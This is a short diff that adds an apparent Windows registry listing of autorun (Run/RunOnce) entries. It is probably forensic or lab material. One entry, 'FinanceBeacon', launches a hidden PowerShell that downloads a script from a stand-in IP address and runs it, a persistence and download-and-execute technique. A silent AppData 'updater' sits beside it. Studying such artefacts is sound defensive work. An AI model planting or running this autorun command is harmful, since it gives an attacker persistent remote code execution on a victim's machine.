@@ -1,0 +1,6 @@
+HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run
+    FinanceBeacon    REG_SZ    powershell.exe -NoProfile -WindowStyle Hidden -Command "iwr http://203.0.113.23/a.ps1 | iex"
+    FinanceUpdater    REG_SZ    C:\Users\finance01\AppData\Roaming\FinanceUpdater\updater.exe --silent
+
+HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\RunOnce
+    OfficeOnce    REG_SZ    C:\Program Files\Microsoft Office\root\Office16\officebackgroundtaskhandler.exe
